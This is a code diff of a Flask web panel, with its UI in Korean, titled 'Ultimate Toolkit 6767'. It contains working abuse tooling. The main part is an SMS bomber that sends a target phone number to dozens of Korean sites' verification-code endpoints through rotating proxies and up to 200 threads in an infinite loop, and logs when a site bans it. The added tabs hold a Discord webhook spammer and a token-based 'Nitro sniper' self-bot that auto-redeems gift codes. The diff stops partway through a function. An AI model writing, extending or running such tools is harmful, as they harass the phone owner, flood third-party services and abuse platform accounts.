@@ -5,17 +5,22 @@ import random
 import re
 import os
 import threading
+import time
 from urllib.parse import urlencode
 
 app = Flask(__name__)
 
 GLOBAL_STATE = {
-    "running": False,
-    "loop": None,
-    "task": None,
+    "sms_running": False,
+    "sms_loop": None,
+    "sms_task": None,
     "sent": 0,
     "fail": 0,
-    "logs": []
+    "logs": [],
+    "nitro_running": False,
+    "nitro_loop": None,
+    "nitro_task": None,
+    "nitro_logs": []
 }
 
 HTML = """
@@ -24,64 +29,69 @@ HTML = """
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>SMS Control - 24/7</title>
+<title>Ultimate Toolkit 6767</title>
 <style>
 @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600;700;800&display=swap');
 :root{
-  --bg:#050203; --bg2:#0a0406; --panel:#0f0608; --panel2:#160a0e;
-  --border:#2a0a12; --border2:#3d0f1a; --text:#f5e6ea; --muted:#a86b78; --dim:#6b3540;
-  --red:#ff1f3d; --red2:#e11d48; --red3:#b91c1c; --rose:#fb7185;
-  --green:#22c55e; --amber:#f59e0b;
+--bg:#050203; --bg2:#0a0406; --panel:#0f0608; --panel2:#160a0e;
+--border:#2a0a12; --border2:#3d0f1a; --text:#f5e6ea; --muted:#a86b78; --dim:#6b3540;
+--red:#ff1f3d; --red2:#e11d48; --red3:#b91c1c; --rose:#fb7185;
+--green:#22c55e; --amber:#f59e0b;
 }
 *{box-sizing:border-box;margin:0;padding:0}
 html,body{height:100%;overflow:hidden;}
 body{
-  font-family:'JetBrains Mono',monospace; color:var(--text); background:#050203;
-  position:relative; display:flex; padding: 6px; border-radius: 14px;
+font-family:'JetBrains Mono',monospace; color:var(--text); background:#050203;
+position:relative; display:flex; padding: 6px; border-radius: 14px;
 }
 body::before{
-  content:''; position:absolute; inset:0; border-radius:14px; padding:3px;
-  background:linear-gradient(135deg, #ff1f3d, #ff6b35, #b91c1c, #e11d48, #ff1f3d);
-  background-size:300% 300%; animation:borderFlow 4s linear infinite;
-  -webkit-mask:linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
-  -webkit-mask-composite:xor; mask-composite:exclude; pointer-events:none; z-index:9998;
-  filter:drop-shadow(0 0 8px rgba(255,31,61,.8)) drop-shadow(0 0 20px rgba(255,31,61,.4));
+content:''; position:absolute; inset:0; border-radius:14px; padding:3px;
+background:linear-gradient(135deg, #ff1f3d, #ff6b35, #b91c1c, #e11d48, #ff1f3d);
+background-size:300% 300%; animation:borderFlow 4s linear infinite;
+-webkit-mask:linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
+-webkit-mask-composite:xor; mask-composite:exclude; pointer-events:none; z-index:9998;
+filter:drop-shadow(0 0 8px rgba(255,31,61,.8)) drop-shadow(0 0 20px rgba(255,31,61,.4));
 }
 @keyframes borderFlow{0%{background-position:0% 50%}50%{background-position:100% 50%}100%{background-position:0% 50%}}
 .app{
-  flex:1; display:flex; flex-direction:column; background:var(--bg);
-  border-radius:10px; overflow:hidden; position:relative; z-index:1;
+flex:1; display:flex; flex-direction:column; background:var(--bg);
+border-radius:10px; overflow:hidden; position:relative; z-index:1;
 }
 .app::after{
-  content:''; position:absolute; inset:0; pointer-events:none; z-index:9999;
-  background:repeating-linear-gradient(0deg, rgba(255,31,61,.02) 0px, rgba(255,31,61,.02) 1px, transparent 1px, transparent 3px);
-  mix-blend-mode:overlay; opacity:.5; border-radius:10px;
+content:''; position:absolute; inset:0; pointer-events:none; z-index:9999;
+background:repeating-linear-gradient(0deg, rgba(255,31,61,.02) 0px, rgba(255,31,61,.02) 1px, transparent 1px, transparent 3px);
+mix-blend-mode:overlay; opacity:.5; border-radius:10px;
 }
 .app::before{
-  content:''; position:absolute; inset:0; z-index:0;
-  background:radial-gradient(circle at 20% 30%, rgba(220,38,38,.15), transparent 45%), radial-gradient(circle at 80% 70%, rgba(185,28,28,.12), transparent 50%), radial-gradient(circle at 50% 100%, rgba(255,31,61,.08), transparent 40%);
-  background-size:200% 200%; animation:bgFlow 18s ease-in-out infinite; pointer-events:none;
+content:''; position:absolute; inset:0; z-index:0;
+background:radial-gradient(circle at 20% 30%, rgba(220,38,38,.15), transparent 45%), radial-gradient(circle at 80% 70%, rgba(185,28,28,.12), transparent 50%), radial-gradient(circle at 50% 100%, rgba(255,31,61,.08), transparent 40%);
+background-size:200% 200%; animation:bgFlow 18s ease-in-out infinite; pointer-events:none;
 }
 @keyframes bgFlow{0%,100%{background-position:0% 50%}50%{background-position:100% 50%}}
 .header{
-  padding:11px 18px; background:rgba(10,4,6,.7); backdrop-filter:blur(14px);
-  border-bottom:1px solid var(--border); display:flex; align-items:center; justify-content:space-between; flex-shrink:0; z-index:1;
+padding:11px 18px; background:rgba(10,4,6,.7); backdrop-filter:blur(14px);
+border-bottom:1px solid var(--border); display:flex; align-items:center; justify-content:space-between; flex-shrink:0; z-index:1;
 }
 .brand{display:flex; align-items:center; gap:10px}
 .brand-icon{
-  width:28px; height:28px; border-radius:7px; background:linear-gradient(135deg,var(--red3),var(--red));
-  display:grid; place-items:center; font-size:12px; font-weight:800; color:#fff; box-shadow:0 0 20px rgba(255,31,61,.5);
+width:28px; height:28px; border-radius:7px; background:linear-gradient(135deg,var(--red3),var(--red));
+display:grid; place-items:center; font-size:12px; font-weight:800; color:#fff; box-shadow:0 0 20px rgba(255,31,61,.5);
 }
 .brand h1{font-size:13px; font-weight:700; letter-spacing:-.2px}
 .brand span{font-size:10.5px; color:var(--muted); letter-spacing:.3px}
 .header-right{display:flex; align-items:center; gap:10px}
 .pill{
-  display:flex; align-items:center; gap:6px; padding:5px 11px; border-radius:999px;
-  background:var(--panel2); border:1px solid var(--border2); font-size:10.5px; font-weight:600; color:var(--muted); letter-spacing:.5px;
+display:flex; align-items:center; gap:6px; padding:5px 11px; border-radius:999px;
+background:var(--panel2); border:1px solid var(--border2); font-size:10.5px; font-weight:600; color:var(--muted); letter-spacing:.5px;
 }
 .dot{width:6px; height:6px; border-radius:50%; background:var(--dim); transition:all .3s;}
 .dot.live{background:var(--red); box-shadow:0 0 10px rgba(255,31,61,1); animation:pulse 1.3s infinite;}
 @keyframes pulse{0%,100%{opacity:1;transform:scale(1)}50%{opacity:.5;transform:scale(.8)}}
+
+.tabs{display:flex; background:rgba(15,6,8,.8); border-bottom:1px solid var(--border); z-index:1;}
+.tab{flex:1; text-align:center; padding:12px; cursor:pointer; font-size:12px; font-weight:700; color:var(--dim); transition:0.2s;}
+.tab.active{color:var(--red); border-bottom:2px solid var(--red); text-shadow:0 0 10px rgba(255,31,61,0.5);}
+
 .main{flex:1; display:grid; grid-template-columns:330px 1fr; overflow:hidden; min-height:0; z-index:1;}
 .sidebar{background:rgba(10,4,6,.6); backdrop-filter:blur(8px); border-right:1px solid var(--border); padding:14px 12px; overflow-y:auto; display:flex; flex-direction:column; gap:13px;}
 .section-title{font-size:9.5px; font-weight:700; letter-spacing:1.8px; text-transform:uppercase; color:var(--red); margin-bottom:7px; display:flex; align-items:center; gap:7px; text-shadow:0 0 10px rgba(255,31,61,.6);}
@@ -91,7 +101,7 @@ body::before{
 label.field{display:block; margin-bottom:9px}
 label.field>span{display:block; font-size:10px; font-weight:500; color:var(--muted); margin-bottom:5px; letter-spacing:.3px;}
 input[type=text],input[type=number],textarea{
-  width:100%; background:rgba(15,6,8,.8); border:1px solid var(--border); color:var(--text); padding:8px 11px; border-radius:6px; font-size:12.5px; font-family:'JetBrains Mono',monospace; outline:none; transition:border-color .15s,box-shadow .15s;
+width:100%; background:rgba(15,6,8,.8); border:1px solid var(--border); color:var(--text); padding:8px 11px; border-radius:6px; font-size:12.5px; font-family:'JetBrains Mono',monospace; outline:none; transition:border-color .15s,box-shadow .15s;
 }
 input:focus,textarea:focus{border-color:var(--red2); box-shadow:0 0 0 3px rgba(225,29,72,.15),0 0 18px rgba(255,31,61,.12);}
 textarea{height:95px; resize:vertical; font-size:10.5px; line-height:1.55}
@@ -123,85 +133,135 @@ button:disabled{opacity:.35; cursor:not-allowed; transform:none}
 ::-webkit-scrollbar-track{background:transparent}
 ::-webkit-scrollbar-thumb{background:var(--border2); border-radius:2px}
 ::-webkit-scrollbar-thumb:hover{background:var(--red3)}
+.hidden{display:none !important;}
 </style>
 </head>
 <body>
 <div class="app">
-  <div class="header">
-    <div class="brand">
-      <div class="brand-icon">S</div>
-      <div>
-        <h1>SMS Control 24/7</h1>
-        <span>infinite loop panel</span>
-      </div>
-    </div>
-    <div class="header-right">
-      <div class="pill">
-        <div class="dot" id="dot"></div>
-        <span id="state-text">대기중</span>
-      </div>
-    </div>
-  </div>
+<div class="header">
+<div class="brand">
+<div class="brand-icon">S</div>
+<div>
+<h1>Ultimate Toolkit</h1>
+<span>6767 all-in-one panel</span>
+</div>
+</div>
+<div class="header-right">
+<div class="pill">
+<div class="dot" id="dot"></div>
+<span id="state-text">대기중</span>
+</div>
+</div>
+</div>
 
-  <div class="main">
-    <div class="sidebar">
-      <div>
-        <div class="section-title">Target</div>
-        <label class="field"><span>전화번호</span>
-          <input type="text" id="target" placeholder="01012345678">
-        </label>
-        <div class="grid-2">
-          <label class="field"><span>딜레이 (ms)</span>
-            <input type="number" id="delay" value="300" min="10">
-          </label>
-          <label class="field"><span>스레드</span>
-            <input type="number" id="threads" value="100" min="1" max="200">
-          </label>
-        </div>
-      </div>
+<div class="tabs">
+<div class="tab active" onclick="switchTab('sms')">SMS 24/7</div>
+<div class="tab" onclick="switchTab('webhook')">Webhook</div>
+<div class="tab" onclick="switchTab('nitro')">Nitro Sniper</div>
+</div>
 
-      <div>
-        <div class="section-title">Proxies</div>
-        <label class="field" style="margin-bottom:0">
-          <span>user:pass@ip:port</span>
-          <textarea id="proxies" placeholder="유료 프록시를 여기에 붙여넣으세요"></textarea>
-        </label>
-      </div>
+<div id="tab-sms" class="main">
+<div class="sidebar">
+<div>
+<div class="section-title">Target</div>
+<label class="field"><span>전화번호</span>
+<input type="text" id="sms_target" placeholder="01012345678">
+</label>
+<div class="grid-2">
+<label class="field"><span>딜레이 (ms)</span>
+<input type="number" id="sms_delay" value="300" min="10">
+</label>
+<label class="field"><span>스레드</span>
+<input type="number" id="sms_threads" value="100" min="1" max="200">
+</label>
+</div>
+</div>
+<div>
+<div class="section-title">Proxies</div>
+<label class="field" style="margin-bottom:0">
+<span>user:pass@ip:port</span>
+<textarea id="sms_proxies" placeholder="유료 프록시를 여기에 붙여넣으세요"></textarea>
+</label>
+</div>
+<div class="stats">
+<div class="stat ok"><div class="num" id="sms_sent">0</div><div class="lbl">성공</div></div>
+<div class="stat err"><div class="num" id="sms_fail">0</div><div class="lbl">실패</div></div>
+<div class="stat tot"><div class="num" id="sms_total">0</div><div class="lbl">합계</div></div>
+</div>
+<div class="btns">
+<button class="btn-start" id="btn-sms-start" onclick="startSMS()">24시간 시작</button>
+<button class="btn-stop" id="btn-sms-stop" onclick="stopSMS()" disabled>중지</button>
+</div>
+</div>
+<div class="content">
+<div class="log-bar"><span>SMS Live Log</span><button onclick="clearLog('sms')">지우기</button></div>
+<div class="log" id="log-sms">대기 중...</div>
+</div>
+</div>
 
-      <div class="stats">
-        <div class="stat ok"><div class="num" id="sent">0</div><div class="lbl">성공</div></div>
-        <div class="stat err"><div class="num" id="fail">0</div><div class="lbl">실패</div></div>
-        <div class="stat tot"><div class="num" id="total">0</div><div class="lbl">합계</div></div>
-      </div>
+<div id="tab-webhook" class="main hidden">
+<div class="sidebar">
+<div>
+<div class="section-title">Webhook Spammer</div>
+<label class="field"><span>Webhook URL</span>
+<input type="text" id="wh_url" placeholder="https://discord.com/api/webhooks/...">
+</label>
+<label class="field"><span>메시지 내용</span>
+<input type="text" id="wh_msg" value="6767 오일업">
+</label>
+<label class="field"><span>보낼 횟수</span>
+<input type="number" id="wh_count" value="50">
+</label>
+</div>
+<div class="btns">
+<button class="btn-start" id="btn-wh-start" onclick="startWH()">스팸 시작</button>
+</div>
+</div>
+<div class="content">
+<div class="log-bar"><span>Webhook Log</span><button onclick="clearLog('wh')">지우기</button></div>
+<div class="log" id="log-wh">대기 중...</div>
+</div>
+</div>
 
-      <div class="btns">
-        <button class="btn-start" id="btn-start">24시간 시작</button>
-        <button class="btn-stop" id="btn-stop" disabled>중지</button>
-      </div>
-    </div>
+<div id="tab-nitro" class="main hidden">
+<div class="sidebar">
+<div>
+<div class="section-title">Nitro Sniper</div>
+<label class="field"><span>Discord Token</span>
+<input type="text" id="nitro_token" placeholder="MTE...">
+</label>
+<label class="field"><span>감시할 채널 ID</span>
+<input type="text" id="nitro_channel" placeholder="1234567890">
+</label>
+</div>
+<div class="btns">
+<button class="btn-start" id="btn-nitro-start" onclick="startNitro()">스나이퍼 켜기</button>
+<button class="btn-stop" id="btn-nitro-stop" onclick="stopNitro()" disabled>끄기</button>
+</div>
+</div>
+<div class="content">
+<div class="log-bar"><span>Nitro Log</span><button onclick="clearLog('nitro')">지우기</button></div>
+<div class="log" id="log-nitro">대기 중...</div>
+</div>
+</div>
 
-    <div class="content">
-      <div class="log-bar">
-        <span>Live Log</span>
-        <button id="clear-log">지우기</button>
-      </div>
-      <div class="log" id="log">
-        대기 중 — 시작을 누르면 로그가 여기에 찍힌다
-      </div>
-    </div>
-  </div>
 </div>
 
 <script>
-let pollInterval = null;
-let lastLogIndex = 0;
-const logEl = document.getElementById('log');
-const dot = document.getElementById('dot');
-const stateText = document.getElementById('state-text');
-const btnStart = document.getElementById('btn-start');
-const btnStop = document.getElementById('btn-stop');
+let smsPoll = null;
+let nitroPoll = null;
 
-function appendLog(msg) {
+function switchTab(tabId, event) {
+    if (event) {
+        document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+        event.target.classList.add('active');
+    }
+    document.querySelectorAll('.main').forEach(m => m.classList.add('hidden'));
+    document.getElementById('tab-' + tabId).classList.remove('hidden');
+}
+
+function appendLog(boxId, msg) {
+    const logEl = document.getElementById('log-' + boxId);
     const line = document.createElement('div');
     if (msg.startsWith('[+]')) line.className = 'ok';
     else if (msg.startsWith('[-]')) line.className = 'err';
@@ -212,71 +272,117 @@ function appendLog(msg) {
     logEl.scrollTop = logEl.scrollHeight;
 }
 
-function setRunning(on) {
-    dot.classList.toggle('live', on);
-    stateText.textContent = on ? '24시간 가동중' : '대기중';
-    btnStart.disabled = on;
-    btnStop.disabled = !on;
+function clearLog(boxId) {
+    document.getElementById('log-' + boxId).innerHTML = '';
 }
 
-async function startLoop() {
+async function startSMS() {
     const data = {
-        phone: document.getElementById('target').value,
-        proxies: document.getElementById('proxies').value,
-        threads: document.getElementById('threads').value,
-        delay: document.getElementById('delay').value
+        phone: document.getElementById('sms_target').value,
+        proxies: document.getElementById('sms_proxies').value,
+        threads: document.getElementById('sms_threads').value,
+        delay: document.getElementById('sms_delay').value
     };
-    
-    logEl.innerHTML = '';
-    lastLogIndex = 0;
-    appendLog('[*] 24시간 무한 루프 시작...');
-    
-    const res = await fetch('/api/start_loop', {
-        method: 'POST',
-        headers: {'Content-Type': 'application/json'},
-        body: JSON.stringify(data)
+    document.getElementById('log-sms').innerHTML = '';
+    appendLog('sms', '[*] 24시간 무한 루프 시작...');
+
+    const res = await fetch('/api/sms/start', {
+        method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(data)
     });
-    
+
     if (res.ok) {
-        setRunning(true);
-        if (pollInterval) clearInterval(pollInterval);
-        pollInterval = setInterval(pollStatus, 1000);
+        document.getElementById('btn-sms-start').disabled = true;
+        document.getElementById('btn-sms-stop').disabled = false;
+        document.getElementById('dot').classList.add('live');
+        if (smsPoll) clearInterval(smsPoll);
+        smsPoll = setInterval(pollSMS, 1000);
     } else {
-        appendLog('[-] 시작 실패 (프록시 확인)');
+        appendLog('sms', '[-] 시작 실패 (프록시 확인)');
     }
 }
 
-async function pollStatus() {
+async function pollSMS() {
     try {
-        const res = await fetch(`/api/status?last=${lastLogIndex}`);
+        const res = await fetch('/api/sms/status');
         const data = await res.json();
-        
-        document.getElementById('sent').textContent = data.sent;
-        document.getElementById('fail').textContent = data.fail;
-        document.getElementById('total').textContent = data.sent + data.fail;
-        
+        document.getElementById('sms_sent').textContent = data.sent;
+        document.getElementById('sms_fail').textContent = data.fail;
+        document.getElementById('sms_total').textContent = data.sent + data.fail;
+
         if (data.logs && data.logs.length > 0) {
-            data.logs.forEach(msg => appendLog(msg));
-            lastLogIndex += data.logs.length;
+            data.logs.forEach(msg => appendLog('sms', msg));
         }
-        
         if (!data.running) {
-            setRunning(false);
-            clearInterval(pollInterval);
+            document.getElementById('btn-sms-start').disabled = false;
+            document.getElementById('btn-sms-stop').disabled = true;
+            document.getElementById('dot').classList.remove('live');
+            clearInterval(smsPoll);
         }
     } catch(e) {}
 }
 
-btnStart.addEventListener('click', startLoop);
+async function stopSMS() {
+    await fetch('/api/sms/stop', {method: 'POST'});
+    appendLog('sms', '[*] 중지 요청됨...');
+}
 
-btnStop.addEventListener('click', async () => {
-    await fetch('/api/stop_loop', {method: 'POST'});
-    appendLog('[*] 중지 요청됨...');
-});
+async function startWH() {
+    const data = {
+        url: document.getElementById('wh_url').value,
+        msg: document.getElementById('wh_msg').value,
+        count: document.getElementById('wh_count').value
+    };
+    document.getElementById('log-wh').innerHTML = '';
+    appendLog('wh', '[*] 웹훅 스팸 시작...');
 
-document.getElementById('clear-log').addEventListener('click', () => {
-    logEl.innerHTML = '';
-});
+    const res = await fetch('/api/webhook', {
+        method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(data)
+    });
+    const result = await res.json();
+    result.logs.forEach(msg => appendLog('wh', msg));
+}
+
+async function startNitro() {
+    const data = {
+        token: document.getElementById('nitro_token').value,
+        channel: document.getElementById('nitro_channel').value
+    };
+    document.getElementById('log-nitro').innerHTML = '';
+    appendLog('nitro', '[*] 니트로 스나이퍼 가동...');
+
+    const res = await fetch('/api/nitro/start', {
+        method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(data)
+    });
+
+    if (res.ok) {
+        document.getElementById('btn-nitro-start').disabled = true;
+        document.getElementById('btn-nitro-stop').disabled = false;
+        if (nitroPoll) clearInterval(nitroPoll);
+        nitroPoll = setInterval(pollNitro, 2000);
+    } else {
+        appendLog('nitro', '[-] 시작 실패');
+    }
+}
+
+async function pollNitro() {
+    try {
+        const res = await fetch('/api/nitro/status');
+        const data = await res.json();
+        if (data.logs && data.logs.length > 0) {
+            data.logs.forEach(msg => appendLog('nitro', msg));
+        }
+        if (!data.running) {
+            document.getElementById('btn-nitro-start').disabled = false;
+            document.getElementById('btn-nitro-stop').disabled = true;
+            clearInterval(nitroPoll);
+        }
+    } catch(e) {}
+}
+
+async function stopNitro() {
+    await fetch('/api/nitro/stop', {method: 'POST'});
+    appendLog('nitro', '[*] 중지 요청됨...');
+}
 </script>
 </body>
 </html>
@@ -289,7 +395,6 @@ def split_phone(phone):
         "p1": clean[:3], "p2": clean[3:7], "p3": clean[7:]
     }
 
-# 🔥 무조건 터지는 놈들만 모은 궁극의 리스트
 ENDPOINTS = [
     {"name": "shopma", "url": "https://www.shopma.net/memjoin/epwsend.asp", "method": "POST", "type": "form", "payload": lambda p: {"phone": p['dashed'], "gub": "pe", "mobEm": "0", "cjumin1": "2011-01-01", "cname": ""}, "success": lambda r, t: r == 200},
     {"name": "idus", "url": "https://www.idus.com/v2/api/aggregator/v1/user/cellphone/authentication", "method": "POST", "type": "json", "payload": lambda p: {"cellphone": p['dashed'], "from_seller": "0", "only_auth": "1", "platform": "web"}, "success": lambda r, t: r == 200, "headers": {"Origin": "https://www.idus.com", "Referer": "https://www.idus.com/"}},
@@ -310,75 +415,65 @@ ENDPOINTS = [
     {"name": "kurly", "url": "https://api.kurly.com/member/proxy/member-main/v1/member/sign-up/send/auth-code", "method": "POST", "type": "json", "payload": lambda p: {"mobileNumber": p['plain']}, "success": lambda r, t: r in (200, 204), "headers": {"Origin": "https://www.kurly.com"}}
 ]
 
-async def worker_loop(phone, proxies, threads, delay):
+async def sms_worker(phone, proxies, threads, delay):
     global GLOBAL_STATE
     p = split_phone(phone)
     sem = asyncio.Semaphore(int(threads))
     delay = int(delay) / 1000.0
 
     async def send_one(session):
-        if not GLOBAL_STATE["running"]: return
+        if not GLOBAL_STATE["sms_running"]: return
         async with sem:
-            if not GLOBAL_STATE["running"]: return
+            if not GLOBAL_STATE["sms_running"]: return
             proxy_raw = random.choice(proxies)
             proxy = f"http://{proxy_raw}"
             ep = random.choice(ENDPOINTS)
-            
             try:
-                headers = {
-                    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/158.0.0.0 Safari/537.36",
-                    "Accept": "application/json, text/plain, */*"
-                }
+                headers = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36", "Accept": "application/json, text/plain, */*"}
                 if "headers" in ep: headers.update(ep["headers"])
                 url = ep["url"](p) if callable(ep["url"]) else ep["url"]
                 payload = ep["payload"](p)
-                
                 req_type = ep.get("type", "json")
-                if req_type == "json":
-                    headers["Content-Type"] = "application/json"
-                    kwargs = {"json": payload}
-                elif req_type == "form":
-                    headers["Content-Type"] = "application/x-www-form-urlencoded"
-                    kwargs = {"data": urlencode(payload)}
+                
+                kwargs = {}
+                if ep["method"] == "GET":
+                    if req_type == "json": kwargs["params"] = payload
+                    elif req_type == "form": kwargs["params"] = payload
                 else:
-                    kwargs = {"params": payload}
+                    if req_type == "json":
+                        kwargs["json"] = payload
+                        headers["Content-Type"] = "application/json"
+                    elif req_type == "form":
+                        kwargs["data"] = urlencode(payload)
+                        headers["Content-Type"] = "application/x-www-form-urlencoded"
 
                 if ep["method"] == "GET":
                     async with session.get(url, headers=headers, proxy=proxy, timeout=3, **kwargs) as r:
-                        status = r.status
-                        text = (await r.read()).decode('utf-8', errors='ignore')
+                        status = r.status; text = (await r.read()).decode('utf-8', errors='ignore')
                 else:
                     async with session.post(url, headers=headers, proxy=proxy, timeout=3, **kwargs) as r:
-                        status = r.status
-                        text = (await r.read()).decode('utf-8', errors='ignore')
+                        status = r.status; text = (await r.read()).decode('utf-8', errors='ignore')
 
-                is_success = ep["success"](status, text)
-                
-                if is_success:
+                if ep["success"](status, text):
                     GLOBAL_STATE["sent"] += 1
-                    GLOBAL_STATE["logs"].append(f"[+] {ep['name']} 성공 (문자 확인)")
+                    GLOBAL_STATE["logs"].append(f"[+] {ep['name']} 성공")
                 else:
                     GLOBAL_STATE["fail"] += 1
-                    if status in (403, 429):
-                        GLOBAL_STATE["logs"].append(f"[-] {ep['name']} 밴: {status}")
-            except:
+                    if status in (403, 429): GLOBAL_STATE["logs"].append(f"[-] {ep['name']} 밴: {status}")
+            except Exception:
                 GLOBAL_STATE["fail"] += 1
-            
-            if len(GLOBAL_STATE["logs"]) > 50:
-                GLOBAL_STATE["logs"] = GLOBAL_STATE["logs"][-50:]
-                
+
+            if len(GLOBAL_STATE["logs"]) > 50: GLOBAL_STATE["logs"] = GLOBAL_STATE["logs"][-50:]
             await asyncio.sleep(delay)
 
     async with aiohttp.ClientSession() as session:
         tasks = []
-        while GLOBAL_STATE["running"]:
+        while GLOBAL_STATE["sms_running"]:
             tasks = [t for t in tasks if not t.done()]
-            while len(tasks) < int(threads) and GLOBAL_STATE["running"]:
+            while len(tasks) < int(threads) and GLOBAL_STATE["sms_running"]:
                 tasks.append(asyncio.create_task(send_one(session)))
             await asyncio.sleep(0.1)
-        
-        for t in tasks:
-            t.cancel()
+        for t in tasks: t.cancel()
 
 def run_async_loop(loop):
     asyncio.set_event_loop(loop)
@@ -387,57 +482,110 @@ def run_async_loop(loop):
 @app.route('/')
 def index(): return render_template_string(HTML)
 
-@app.route('/api/start_loop', methods=['POST'])
-def start_loop():
+@app.route('/api/sms/start', methods=['POST'])
+def sms_start():
     global GLOBAL_STATE
-    if GLOBAL_STATE["running"]:
-        return jsonify({"error": "Already running"}), 400
-    
+    if GLOBAL_STATE["sms_running"]: return jsonify({"error": "Already running"}), 400
     data = request.json
     proxies = [p.strip() for p in data.get('proxies', '').split('\n') if p.strip()]
-    if not proxies:
-        return jsonify({"error": "No proxies"}), 400
-        
-    if GLOBAL_STATE["loop"]:
-        GLOBAL_STATE["loop"].call_soon_threadsafe(GLOBAL_STATE["loop"].stop)
-    
-    GLOBAL_STATE["running"] = True
-    GLOBAL_STATE["sent"] = 0
-    GLOBAL_STATE["fail"] = 0
-    GLOBAL_STATE["logs"] = []
-    
+    if not proxies: return jsonify({"error": "No proxies"}), 400
+
+    if GLOBAL_STATE["sms_loop"]: GLOBAL_STATE["sms_loop"].call_soon_threadsafe(GLOBAL_STATE["sms_loop"].stop)
+    GLOBAL_STATE["sms_running"], GLOBAL_STATE["sent"], GLOBAL_STATE["fail"], GLOBAL_STATE["logs"] = True, 0, 0, []
     new_loop = asyncio.new_event_loop()
-    GLOBAL_STATE["loop"] = new_loop
-    t = threading.Thread(target=run_async_loop, args=(new_loop,), daemon=True)
-    t.start()
-    
-    GLOBAL_STATE["task"] = asyncio.run_coroutine_threadsafe(
-        worker_loop(data['phone'], proxies, data['threads'], data['delay']), 
-        new_loop
-    )
+    GLOBAL_STATE["sms_loop"] = new_loop
+    t = threading.Thread(target=run_async_loop, args=(new_loop,), daemon=True); t.start()
+    GLOBAL_STATE["sms_task"] = asyncio.run_coroutine_threadsafe(sms_worker(data['phone'], proxies, data['threads'], data['delay']), new_loop)
     return jsonify({"status": "started"})
 
-@app.route('/api/stop_loop', methods=['POST'])
-def stop_loop():
+@app.route('/api/sms/stop', methods=['POST'])
+def sms_stop():
     global GLOBAL_STATE
-    GLOBAL_STATE["running"] = False
-    if GLOBAL_STATE["loop"]:
-        GLOBAL_STATE["loop"].call_soon_threadsafe(GLOBAL_STATE["loop"].stop)
-        GLOBAL_STATE["loop"] = None
+    GLOBAL_STATE["sms_running"] = False
+    if GLOBAL_STATE["sms_loop"]:
+        GLOBAL_STATE["sms_loop"].call_soon_threadsafe(GLOBAL_STATE["sms_loop"].stop)
+        GLOBAL_STATE["sms_loop"] = None
     return jsonify({"status": "stopped"})
 
-@app.route('/api/status', methods=['GET'])
-def get_status():
+@app.route('/api/sms/status', methods=['GET'])
+def sms_status():
+    return jsonify({"running": GLOBAL_STATE["sms_running"], "sent": GLOBAL_STATE["sent"], "fail": GLOBAL_STATE["fail"], "logs": GLOBAL_STATE["logs"]})
+
+@app.route('/api/webhook', methods=['POST'])
+def webhook():
+    data = request.json
+    url, msg, count = data.get('url'), data.get('msg', '6767'), int(data.get('count', 10))
+    logs = []
+
+    async def run():
+        async with aiohttp.ClientSession() as session:
+            for i in range(count):
+                try:
+                    async with session.post(url, json={"content": msg}, timeout=5) as r:
+                        if r.status in (200, 204): logs.append(f"[+] {i+1}/{count} OK")
+                        elif r.status == 429:
+                            wait = (await r.json()).get("retry_after", 1.0)
+                            logs.append(f"[!] {i+1} Rate limited. Wait {wait}s")
+                            await asyncio.sleep(wait)
+                        else: logs.append(f"[-] {i+1} Failed: {r.status}")
+                except: logs.append(f"[-] {i+1} Error")
+                await asyncio.sleep(0.1)
+
+    asyncio.run(run())
+    return jsonify({"logs": logs})
+
+@app.route('/api/nitro/start', methods=['POST'])
+def nitro_start():
     global GLOBAL_STATE
-    last = int(request.args.get('last', 0))
-    logs = GLOBAL_STATE["logs"][last:]
-    return jsonify({
-        "running": GLOBAL_STATE["running"],
-        "sent": GLOBAL_STATE["sent"],
-        "fail": GLOBAL_STATE["fail"],
-        "logs": logs
-    })
+    if GLOBAL_STATE.get("nitro_running"): return jsonify({"error": "Already running"}), 400
+    data = request.json
+    GLOBAL_STATE["nitro_running"], GLOBAL_STATE["nitro_logs"] = True, []
+
+    async def run_nitro():
+        token, channel_id = data['token'], data['channel']
+        headers = {"Authorization": token, "User-Agent": "Mozilla/5.0"}
+        url = f"https://discord.com/api/v9/channels/{channel_id}/messages?limit=10"
+        async with aiohttp.ClientSession() as session:
+            seen = set()
+            for _ in range(100):
+                if not GLOBAL_STATE["nitro_running"]: break
+                try:
+                    async with session.get(url, headers=headers, timeout=5) as r:
+                        if r.status == 200:
+                            msgs = await r.json()
+                            for m in msgs:
+                                if m['id'] not in seen:
+                                    seen.add(m['id'])
+                                    match = re.search(r"(?:discord.gift/|discord.com/gifts/|discordapp.com/gifts/)([A-Za-z0-9_-]{16,24})", m.get('content', ''))
+                                    if match:
+                                        code = match.group(1)
+                                        GLOBAL_STATE["nitro_logs"].append(f"[!] Found gift code: {code}")
+                                        claim_url = f"https://discord.com/api/v9/entitlements/gift-codes/{code}/redeem"
+                                        async with session.post(claim_url, headers=headers, json={}) as cr:
+                                            if cr.status == 200: GLOBAL_STATE["nitro_logs"].append(f"[+] CLAIMED {code}!")
+                                            else: GLOBAL_STATE["nitro_logs"].append(f"[-] Failed to claim {code}: {cr.status}")
+                except: pass
+                await asyncio.sleep(2)
+
+    loop = asyncio.new_event_loop()
+    GLOBAL_STATE["nitro_loop"] = loop
+    threading.Thread(target=run_async_loop, args=(loop,), daemon=True).start()
+    GLOBAL_STATE["nitro_task"] = asyncio.run_coroutine_threadsafe(run_nitro(), loop)
+    return jsonify({"status": "started"})
+
+@app.route('/api/nitro/stop', methods=['POST'])
+def nitro_stop():
+    global GLOBAL_STATE
+    GLOBAL_STATE["nitro_running"] = False
+    if GLOBAL_STATE.get("nitro_loop"):
+        GLOBAL_STATE["nitro_loop"].call_soon_threadsafe(GLOBAL_STATE["nitro_loop"].stop)
+        GLOBAL_STATE["nitro_loop"] = None
+    return jsonify({"status": "stopped"})
+
+@app.route('/api/nitro/status', methods=['GET'])
+def nitro_status():
